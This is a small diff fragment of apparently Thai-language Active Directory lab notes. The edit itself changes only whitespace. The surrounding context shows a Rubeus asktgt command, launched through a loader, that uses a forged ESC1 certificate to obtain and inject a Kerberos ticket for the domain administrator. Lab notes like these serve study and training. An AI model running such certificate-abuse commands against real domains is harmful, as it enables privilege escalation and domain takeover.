@@ -72,7 +72,7 @@ C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:administr
 ```powershell
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:moneycorp.local\administrator /dc:mcorp-dc.moneycorp.local /certificate:C:\AD\Tools\esc1.pfx /password:123456 /ptt
 ```
-
+		
 → ได้ TGT ของ Administrator เลยครับ
 
 ---
